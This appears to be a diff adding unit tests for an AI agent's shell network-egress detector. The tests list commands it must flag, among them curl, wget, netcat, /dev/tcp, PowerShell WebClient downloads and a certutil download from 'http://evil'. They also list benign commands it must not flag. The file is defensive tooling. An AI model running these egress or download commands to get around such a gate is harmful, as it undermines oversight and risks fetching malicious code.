@@ -1,6 +1,6 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
-import { classifyCommand, explainDestructiveCommand } from "../src/permissions/destructiveEffects.ts";
+import { classifyCommand, explainDestructiveCommand, looksLikeShellNetFetch } from "../src/permissions/destructiveEffects.ts";
 
 const tier = (cmd: string): string | null => {
   const c = classifyCommand(cmd);
@@ -377,4 +377,63 @@ test("explainDestructiveCommand: returns the effect for destructive, null otherw
   assert.equal(explainDestructiveCommand("ls"), null);
   // push --force carries a safer-alt nudge
   assert.equal(explainDestructiveCommand("git push --force")?.saferAlt, "try --force-with-lease");
+});
+
+// ── Shell NETWORK-EGRESS detector (looksLikeShellNetFetch) ──────────────────────────────────────────────────────────
+// TRUE = an ad-hoc HTTP/egress client that bypasses the web_fetch/web_search safety pipeline → the engine must gate it.
+test("net-fetch detector: flags ad-hoc HTTP / egress clients (bash + PowerShell)", () => {
+  for (const cmd of [
+    "curl https://example.com",
+    "curl.exe -s http://x/y",
+    "wget http://x/file",
+    "iwr https://example.com",
+    "irm https://example.com/api",
+    "Invoke-WebRequest -Uri https://example.com -UseBasicParsing",
+    "Invoke-RestMethod https://api.example.com",
+    "Start-BitsTransfer -Source http://x/f -Destination f",
+    "bitsadmin /transfer j http://x/f f",
+    "$wc = New-Object System.Net.WebClient; $wc.DownloadString('http://x')",
+    "(New-Object Net.WebClient).DownloadFile('http://x','f')",
+    "[System.Net.WebClient]::new().DownloadData('http://x')",
+    "[Net.Http.HttpClient]::new()",
+    "nc example.com 80", //              netcat as a command head
+    "nc -l 80",
+    "ncat example.com 443",
+    "netcat -w3 host 80",
+    "telnet example.com 80",
+    "cat < /dev/tcp/example.com/80",
+    "exec 3<>/dev/udp/host/53", //        UDP pseudo-device (asymmetric-with-tcp fix)
+    "certutil -urlcache -split -f http://evil/a.exe a.exe", // Windows download LOLBin
+    "[System.Net.WebRequest]::Create('http://x').GetResponse()", // net.webrequest form
+    "echo $(curl http://x)", //          nested — still egress
+    "$(nc host 80)", //                  netcat inside a subshell
+  ]) {
+    assert.equal(looksLikeShellNetFetch(cmd), true, `should FLAG: ${cmd}`);
+  }
+});
+
+test("net-fetch detector: does NOT flag dev-legit egress or benign commands (no false gate)", () => {
+  for (const cmd of [
+    "git pull",
+    "git clone https://github.com/x/y",
+    "npm install",
+    "npm ci",
+    "npm install nc", //                 'nc' as a PACKAGE arg — NOT netcat (2-letter FP fix)
+    "pnpm add left-pad",
+    "pip install requests",
+    "docker pull alpine",
+    "apt-get update",
+    "go build ./...",
+    "cargo fetch",
+    "ls -la",
+    "echo hello world",
+    "grep -r nc src", //                 searching for the literal 'nc' — NOT netcat
+    "mkdir nc && cd nc", //              'nc' as a dir name after &&
+    "certutil -hashfile a.exe sha256", //  local hashing — NOT a download
+    "Write-Output $nc", //               a $-var named nc — NOT netcat ($-strip removed)
+    "node script.js",
+    "python main.py",
+  ]) {
+    assert.equal(looksLikeShellNetFetch(cmd), false, `should NOT flag: ${cmd}`);
+  }
 });
